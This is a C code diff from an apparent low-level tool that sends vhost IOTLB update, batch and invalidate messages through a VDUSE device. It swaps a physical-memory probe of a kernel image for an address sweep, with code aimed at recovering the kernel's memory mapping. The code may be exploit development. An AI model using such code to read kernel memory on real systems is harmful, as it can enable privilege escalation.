-     * spot in the on-disk image whose contents are known. */
-    if (getenv("LMM_PROBE") && st->probe_at) {
-        unsigned char back[8] = {0};
-        unsigned char want[8] = {0};
-        FILE *verify = fopen(kernel_image, "rb");
+    st->pgdir_shift = 39;
+    /* Sweep the address we name, to find out whether the failure depends on
+     * the value rather than on the sequence. */
+    if (getenv("LMM_PROBE_VHOST")) {
+        struct {
+            __u32 type;
+            __u32 asid;
+            struct vhost_iotlb_msg msg;
+        } m;
 
-        if (verify) {
-            if (fseek(verify, (long)0x200000, SEEK_SET) == 0)
-                if (fread(want, 1, sizeof want, verify) != sizeof want) {}
-            fclose(verify);
+        for (int pass = 0; pass < 2; pass++) {
+            if (pass == 1) {
+                /* Drop every entry the previous pass installed, so the next
+                 * round starts from an empty address space. */
+                struct {
+                    __u32 type;
+                    __u32 asid;
+                    struct vhost_iotlb_msg msg;
+                } inv;
+
+                memset(&inv, 0, sizeof inv);
+                inv.type = VHOST_IOTLB_MSG_V2;
+                inv.msg.type = VHOST_IOTLB_INVALIDATE;
+                inv.msg.iova = 0;
+                inv.msg.size = ~0ULL;
+                {
+                    ssize_t dropped = write(st->vhost_fd, &inv, sizeof inv);
+
+                    say("probe invalidate all -> %zd", dropped);
+                }
+            }
+            for (uint64_t step = 0; step < 3; step++) {
+                uint64_t uaddr =
+                    (uint64_t)(uintptr_t)st->window + step * (1ULL << 28);
+
+                if (pass == 0) {
+                    memset(&m, 0, sizeof m);
+                    m.type = VHOST_IOTLB_MSG_V2;
+                    m.msg.type = VHOST_IOTLB_BATCH_BEGIN;
+                    {
+                        ssize_t begun = write(st->vhost_fd, &m, sizeof m);
+
+                        (void)begun;
+                    }
+                }
+                memset(&m, 0, sizeof m);
+                m.type = VHOST_IOTLB_MSG_V2;
+                m.msg.type = VHOST_IOTLB_UPDATE;
+                m.msg.iova = LMM_VDUSE_IOVA + step * LMM_VDUSE_PAGE;
+                m.msg.size = LMM_VDUSE_PAGE;
+                m.msg.uaddr = uaddr;
+                m.msg.perm = VHOST_ACCESS_RW;
+                ssize_t written = write(st->vhost_fd, &m, sizeof m);
+
+                say("probe pass=%d iova=0x%llx uaddr=0x%llx -> %zd", pass,
+                    (unsigned long long)m.msg.iova,
+                    (unsigned long long)uaddr, written);
+                if (step == 2 && pass == 0) {
+                    memset(&m, 0, sizeof m);
+                    m.type = VHOST_IOTLB_MSG_V2;
+                    m.msg.type = VHOST_IOTLB_BATCH_END;
+                    say("probe pass=%d batch_end -> %zd", pass,
+                        write(st->vhost_fd, &m, sizeof m));
+                }
+            }
         }
-        if (read_physical(st, st->probe_at, back, sizeof back) == 0)
-            fprintf(stderr, "[probe] pa=0x%llx got=%02x%02x%02x%02x "
-                            "want=%02x%02x%02x%02x\n",
-                    (unsigned long long)st->probe_at,
-                    back[0], back[1], back[2], back[3],
-                    want[0], want[1], want[2], want[3]);
-        else
-            fprintf(stderr, "[probe] read failed\n");
     }
 
-    st->pgdir_shift = 39;
-    if (translate_boot(st, kernel_image) < 0) {
+    if (translate_boot(st) < 0) {
         say("could not recover the kernel image mapping");
         lmm_vduse_release();
         return -ENOENT;
